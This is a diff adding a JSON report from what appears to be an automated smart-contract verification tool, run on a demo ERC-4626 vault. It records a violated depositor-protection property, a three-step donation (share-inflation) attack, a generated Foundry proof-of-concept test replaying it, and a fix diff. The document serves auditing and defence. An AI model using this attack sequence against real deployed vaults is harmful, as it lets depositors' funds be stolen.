@@ -1,0 +1,153 @@
+{
+  "schema": "qedra.verify-report/1",
+  "qedra_version": "0.0.1",
+  "generated_at": "2026-12-11T11:05:41+00:00",
+  "project": "project",
+  "fixture": "VaultFixture",
+  "system": [
+    {
+      "path": "src/Vault.sol",
+      "line": 6
+    },
+    {
+      "path": "src/Vault.sol",
+      "line": 59
+    }
+  ],
+  "properties": [
+    {
+      "id": "no_free_lunch",
+      "statement": "No sequence of attacker transactions leaves an attacker account with more of some tracked asset (Ether or a fixture token) and less of none while a fixture account ends with less of some tracked asset.",
+      "economic": true,
+      "applies": true,
+      "outcome": "UNKNOWN",
+      "unknown_reason": "timeout",
+      "checker": "halmos",
+      "detail": "fuzzing (8192 runs x 24 calls) found no counterexample; halmos timed out after 120.0s",
+      "scope": null,
+      "poc_test": null,
+      "poc_steps": [],
+      "attack_source": null
+    },
+    {
+      "id": "ownership_integrity",
+      "statement": "No attacker transaction changes the owner() of any fixture contract.",
+      "economic": false,
+      "applies": false,
+      "outcome": "UNKNOWN",
+      "unknown_reason": "out_of_scope",
+      "checker": "-",
+      "detail": "template does not apply to this fixture",
+      "scope": null,
+      "poc_test": null,
+      "poc_steps": [],
+      "attack_source": null
+    },
+    {
+      "id": "proxy_implementation_integrity",
+      "statement": "No attacker transaction changes the EIP-1967 implementation slot of any fixture proxy.",
+      "economic": false,
+      "applies": false,
+      "outcome": "UNKNOWN",
+      "unknown_reason": "out_of_scope",
+      "checker": "-",
+      "detail": "template does not apply to this fixture",
+      "scope": null,
+      "poc_test": null,
+      "poc_steps": [],
+      "attack_source": null
+    },
+    {
+      "id": "access_control_admin",
+      "statement": "No attacker account obtains DEFAULT_ADMIN_ROLE on any fixture AccessControl contract.",
+      "economic": false,
+      "applies": false,
+      "outcome": "UNKNOWN",
+      "unknown_reason": "out_of_scope",
+      "checker": "-",
+      "detail": "template does not apply to this fixture",
+      "scope": null,
+      "poc_test": null,
+      "poc_steps": [],
+      "attack_source": null
+    },
+    {
+      "id": "amm_constant_product",
+      "statement": "No attacker transaction decreases reserve0 * reserve1 of any fixture pair exposing getReserves().",
+      "economic": true,
+      "applies": false,
+      "outcome": "UNKNOWN",
+      "unknown_reason": "out_of_scope",
+      "checker": "-",
+      "detail": "template does not apply to this fixture",
+      "scope": null,
+      "poc_test": null,
+      "poc_steps": [],
+      "attack_source": null
+    },
+    {
+      "id": "erc3156_liveness",
+      "statement": "After any attacker transactions, an honest ERC-3156 borrower that repays amount plus fee can still flash-borrow one unit from every lender that offered a loan after setUp.",
+      "economic": false,
+      "applies": false,
+      "outcome": "UNKNOWN",
+      "unknown_reason": "out_of_scope",
+      "checker": "-",
+      "detail": "template does not apply to this fixture",
+      "scope": null,
+      "poc_test": null,
+      "poc_steps": [],
+      "attack_source": null
+    },
+    {
+      "id": "erc4626_depositor_protection",
+      "statement": "After any attacker transactions, an honest deposit of one whole asset unit into any ERC-4626 vault, redeemed at once, returns at least 99% of it.",
+      "economic": true,
+      "applies": true,
+      "outcome": "VIOLATED",
+      "unknown_reason": null,
+      "checker": "foundry-invariant",
+      "detail": "found by foundry invariant fuzzing; 3 attacker transaction(s)",
+      "scope": null,
+      "poc_test": "test_QEDRA_erc4626_depositor_protection",
+      "poc_steps": [
+        {
+          "sender": "address(uint160(uint256(0x0000000000000000000000005991a2df15a8f6a256d3ec51e99254cd3fb576a9)))",
+          "call": "src/Vault.sol:DemoToken.approve(address,uint256)(0x2e234DAe75C793f67A35089C9d99245E1C58470b, 372536306337092371065458188526398918317523146785 [3.725e47])",
+          "english": "the attacker calls DemoToken.approve(0x2e234DAe75C793f67A35089C9d99245E1C58470b, 372536306337092371065458188526398918317523146785)"
+        },
+        {
+          "sender": "address(uint160(uint256(0x0000000000000000000000005991a2df15a8f6a256d3ec51e99254cd3fb576a9)))",
+          "call": "src/Vault.sol:Vault.deposit(uint256,address)(14922 [1.492e4], 0x4e59b44847b379578588920cA78FbF26c0B4956C)",
+          "english": "the attacker calls Vault.deposit(14922, 0x4e59b44847b379578588920cA78FbF26c0B4956C)"
+        },
+        {
+          "sender": "address(uint160(uint256(0x0000000000000000000000007aa52c85300d1f3b774dd5c0f203a6236a1093ad)))",
+          "call": "src/Vault.sol:DemoToken.transfer(address,uint256)(0x2e234DAe75C793f67A35089C9d99245E1C58470b, 1000000000000000000000 [1e21])",
+          "english": "the attacker calls DemoToken.transfer(0x2e234DAe75C793f67A35089C9d99245E1C58470b, 1000000000000000000000)"
+        }
+      ],
+      "attack_source": null
+    }
+  ],
+  "poc_source": "// SPDX-License-Identifier: LicenseRef-QEDRA-Proprietary\n// Generated by QEDRA. Do not edit.\npragma solidity >=0.8.20;\n\nimport {VaultFixture} from \"../VaultFixture.t.sol\";\nimport {QedraBase, QedraSVM} from \"./QedraBase.sol\";\nimport {StdCheatsSafe} from \"forge-std/StdCheats.sol\";\nimport {QedraAttacker} from \"./QedraBase.sol\";\n\ncontract QedraPoc is VaultFixture, QedraBase {\n    function makeAddr(string memory name) internal override(StdCheatsSafe, QedraBase) returns (address) {\n        return QedraBase.makeAddr(name);\n    }\n\n    function setUp() public override {\n        super.setUp();\n        _qedraInit();\n    }\n\n    function _qedraFixtureAccounts() internal view override returns (address[] memory a) {\n        a = new address[](3);\n        a[0] = address(token);\n        a[1] = address(vault);\n        a[2] = address(alice);\n    }\n\n    function _qedraFixtureContracts() internal view override returns (address[] memory a) {\n        a = new address[](2);\n        a[0] = address(token);\n        a[1] = address(vault);\n    }\n\n    function _qedraFixtureEOAs() internal view override returns (address[] memory a) {\n        a = new address[](1);\n        a[0] = address(alice);\n    }\n\n    /// QEDRA PoC (foundry invariant fuzzing): After any attacker transactions, an honest deposit of one whole asset unit into any ERC-4626 vault, redeemed at once, returns at least 99% of it.\n    /// Each step is one attacker transaction; the final assertion is the property.\n    function test_QEDRA_erc4626_depositor_protection() public {\n        // step 1: src/Vault.sol:DemoToken.approve(address,uint256)(0x2e234DAe75C793f67A35089C9d99245E1C58470b, 372536306337092371065458188526398918317523146785 [3.725e47])\n        vm.prank(address(uint160(uint256(0x0000000000000000000000005991a2df15a8f6a256d3ec51e99254cd3fb576a9))));\n        (bool ok1,) = payable(address(uint160(uint256(0x0000000000000000000000005615deb798bb3e4dfa0139dfa1b3d433cc23b72f)))).call{value: 0}(hex\"095ea7b30000000000000000000000002e234dae75c793f67a35089c9d99245e1c58470b00000000000000000000000041411b10f04a41c8d619d3672a6c9c45c1551821\");\n        ok1;\n        // step 2: src/Vault.sol:Vault.deposit(uint256,address)(14922 [1.492e4], 0x4e59b44847b379578588920cA78FbF26c0B4956C)\n        vm.prank(address(uint160(uint256(0x0000000000000000000000005991a2df15a8f6a256d3ec51e99254cd3fb576a9))));\n        (bool ok2,) = payable(address(uint160(uint256(0x0000000000000000000000002e234dae75c793f67a35089c9d99245e1c58470b)))).call{value: 0}(hex\"6e553f650000000000000000000000000000000000000000000000000000000000003a4a0000000000000000000000004e59b44847b379578588920ca78fbf26c0b4956c\");\n        ok2;\n        // step 3: src/Vault.sol:DemoToken.transfer(address,uint256)(0x2e234DAe75C793f67A35089C9d99245E1C58470b, 1000000000000000000000 [1e21])\n        vm.prank(address(uint160(uint256(0x0000000000000000000000007aa52c85300d1f3b774dd5c0f203a6236a1093ad))));\n        (bool ok3,) = payable(address(uint160(uint256(0x0000000000000000000000005615deb798bb3e4dfa0139dfa1b3d433cc23b72f)))).call{value: 0}(hex\"a9059cbb0000000000000000000000002e234dae75c793f67a35089c9d99245e1c58470b00000000000000000000000000000000000000000000003635c9adc5dea00000\");\n        ok3;\n        assertTrue(_qVaultHolds(), \"QEDRA:erc4626_depositor_protection\");\n    }\n}\n",
+  "fix": {
+    "finding": "erc4626_depositor_protection",
+    "source": "supplied",
+    "explanation": "The vault priced shares from its live token balance, so a donation moved the share price and made the next honest deposit round down to zero shares. The fix prices shares from the assets the vault accounts for (managedAssets) and rejects deposits that would mint zero shares.",
+    "diff": "--- a/src/Vault.sol\n+++ b/src/Vault.sol\n@@ -59,6 +59,7 @@\n contract Vault {\n     DemoToken public immutable token;\n     uint256 public totalSupply;\n+    uint256 public managedAssets; // assets the vault accounts for; tokens donated directly are ignored\n     mapping(address => uint256) public balanceOf;\n \n     constructor(DemoToken token_) {\n@@ -70,7 +71,7 @@\n     }\n \n     function totalAssets() public view returns (uint256) {\n-        return token.balanceOf(address(this));\n+        return managedAssets;\n     }\n \n     function convertToShares(uint256 assets) public view returns (uint256) {\n@@ -85,7 +86,9 @@\n \n     function deposit(uint256 assets, address receiver) external returns (uint256 shares) {\n         shares = convertToShares(assets);\n+        require(shares > 0, \"zero shares\");\n         require(token.transferFrom(msg.sender, address(this), assets), \"pull\");\n+        managedAssets += assets;\n         totalSupply += shares;\n         balanceOf[receiver] += shares;\n     }\n@@ -95,6 +98,7 @@\n         assets = convertToAssets(shares);\n         balanceOf[owner] -= shares;\n         totalSupply -= shares;\n+        managedAssets -= assets;\n         require(token.transfer(receiver, assets), \"push\");\n     }\n }\n",
+    "applied": true,
+    "compiles": true,
+    "poc_passes": true,
+    "recheck_outcome": "UNKNOWN",
+    "recheck_detail": "erc4626_depositor_protection: fuzzing (8192 runs x 24 calls) found no counterexample; no symbolic check for this template. ",
+    "verified": false,
+    "error": null
+  },
+  "seconds": 153.6,
+  "cost_usd": "0.0000",
+  "removed_tests": [
+    "test_inflation_attack"
+  ],
+  "excluded_from_symbolic": []
+}
